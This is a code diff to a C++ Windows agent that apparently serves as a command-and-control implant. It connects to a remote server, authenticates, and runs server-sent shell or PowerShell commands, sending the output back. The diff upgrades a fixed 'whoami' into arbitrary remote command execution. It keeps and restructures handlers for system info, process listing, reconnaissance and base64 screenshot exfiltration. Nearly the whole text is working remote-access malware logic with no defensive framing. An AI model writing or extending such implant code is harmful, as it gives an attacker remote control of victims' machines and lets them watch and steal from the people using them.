@@ -14,6 +14,7 @@
 #include <iostream>
 #include <thread>
 #include <chrono>
+#include <sstream>
 
 static std::string gen_id() {
     char buf[16]{};
@@ -21,16 +22,47 @@ static std::string gen_id() {
     return buf;
 }
 
+static std::string json_escape(const std::string& s) {
+    std::string o;
+    o.reserve(s.size() + 16);
+    for (unsigned char c : s) {
+        switch (c) {
+        case '\\': o += "\\\\"; break;
+        case '"':  o += "\\\""; break;
+        case '\n': o += "\\n"; break;
+        case '\r': o += "\\r"; break;
+        case '\t': o += "\\t"; break;
+        default:
+            if (c < 0x20) { char b[8]; sprintf_s(b, "\\u%04x", c); o += b; }
+            else o += static_cast<char>(c);
+        }
+    }
+    return o;
+}
+
+static std::string extract_str(const std::string& frame, const std::string& key) {
+    auto k = frame.find("\"" + key + "\"");
+    if (k == std::string::npos) return {};
+    auto c = frame.find(':', k);
+    if (c == std::string::npos) return {};
+    auto q1 = frame.find('"', c);
+    if (q1 == std::string::npos) return {};
+    auto q2 = frame.find('"', q1 + 1);
+    if (q2 == std::string::npos) return {};
+    return frame.substr(q1 + 1, q2 - q1 - 1);
+}
+
 int main(int argc, char** argv) {
     AgentConfig cfg;
     std::string cfgpath = resolve_config_path();
     load_config(cfgpath, cfg);
+    bool debug = false;
     for (int i = 1; i < argc; ++i) {
         std::string a = argv[i];
-        if (a == "--host" && i+1 < argc) cfg.host = argv[++i];
-        else if (a == "--port" && i+1 < argc) cfg.port = atoi(argv[++i]);
-        else if (a == "--token" && i+1 < argc) cfg.secret = argv[++i];
-        else if (a == "--console") AllocConsole();
+        if (a == "--host" && i + 1 < argc) cfg.host = argv[++i];
+        else if (a == "--port" && i + 1 < argc) cfg.port = atoi(argv[++i]);
+        else if (a == "--token" && i + 1 < argc) cfg.secret = argv[++i];
+        else if (a == "--console") { AllocConsole(); debug = true; }
     }
     std::string agent_id = gen_id();
     Network net;
@@ -40,24 +72,51 @@ int main(int argc, char** argv) {
             if (do_auth(net, cfg.secret, agent_id, cfg.host)) {
                 delay = cfg.reconnect_initial;
                 log_line("authenticated " + agent_id);
+                if (debug) std::cout << "[+] authenticated " << agent_id << std::endl;
                 while (net.connected()) {
                     std::string frame;
                     if (!net.recv_frame(frame)) break;
+                    if (debug) std::cout << "[<] " << frame.substr(0, 120) << std::endl;
+
                     if (frame.find("\"ping\"") != std::string::npos) {
                         net.send_frame("{\"type\":\"pong\"}");
-                    } else if (frame.find("\"cmd\"") != std::string::npos) {
-                        auto out = run_cmd("whoami");
-                        net.send_frame("{\"type\":\"result\",\"output\":\"" + out + "\"}");
-                    } else if (frame.find("sysinfo") != std::string::npos) {
-                        net.send_frame("{\"type\":\"result\",\"output\":\"" + get_sysinfo() + "\"}");
-                    } else if (frame.find("pslist") != std::string::npos) {
-                        net.send_frame("{\"type\":\"result\",\"output\":\"" + list_processes() + "\"}");
-                    } else if (frame.find("recon") != std::string::npos) {
-                        net.send_frame("{\"type\":\"result\",\"output\":\"" + recon() + "\"}");
-                    } else if (frame.find("screenshot") != std::string::npos) {
-                        auto b64 = capture_screenshot_b64();
-                        net.send_frame("{\"type\":\"result\",\"file_b64\":\"" + b64 + "\"}");
+                        continue;
                     }
+
+                    std::string mode = extract_str(frame, "mode");
+                    std::string cmd  = extract_str(frame, "cmd");
+                    if (mode.empty()) {
+                        if (cmd == "sysinfo" || cmd == "pslist" || cmd == "recon" || cmd == "screenshot")
+                            mode = cmd;
+                        else if (!cmd.empty())
+                            mode = "cmd";
+                    }
+
+                    std::string out;
+                    if (mode == "sysinfo") {
+                        out = get_sysinfo();
+                    } else if (mode == "pslist") {
+                        out = list_processes();
+                    } else if (mode == "recon") {
+                        out = recon();
+                    } else if (mode == "screenshot") {
+                        auto b64 = capture_screenshot_b64();
+                        std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"output\":\"screenshot\"}";
+                        net.send_frame(resp);
+                        continue;
+                    } else if (mode == "ps") {
+                        out = run_ps(cmd);
+                    } else if (mode == "cmd" || mode == "exec") {
+                        if (cmd.rfind("cmd ", 0) == 0) cmd = cmd.substr(4);
+                        if (cmd.rfind("ps ", 0) == 0) { out = run_ps(cmd.substr(3)); }
+                        else out = run_cmd(cmd.empty() ? "whoami" : cmd);
+                    } else {
+                        out = "unknown mode: " + mode;
+                    }
+
+                    std::string resp = "{\"type\":\"result\",\"output\":\"" + json_escape(out) + "\"}";
+                    net.send_frame(resp);
+                    if (debug) std::cout << "[>] result " << out.size() << " bytes" << std::endl;
                 }
             }
             net.disconnect();
